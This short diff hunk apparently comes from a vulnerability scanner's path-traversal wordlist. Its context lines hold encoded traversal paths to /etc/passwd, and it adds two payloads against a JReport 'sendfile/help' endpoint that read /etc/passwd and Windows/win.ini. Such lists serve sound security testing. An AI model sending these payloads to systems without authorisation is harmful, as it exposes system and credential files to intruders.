@@ -59,3 +59,5 @@
 /public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
 /{{rand_text_alpha(10)}}
 /static/..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
+/jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
+/jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
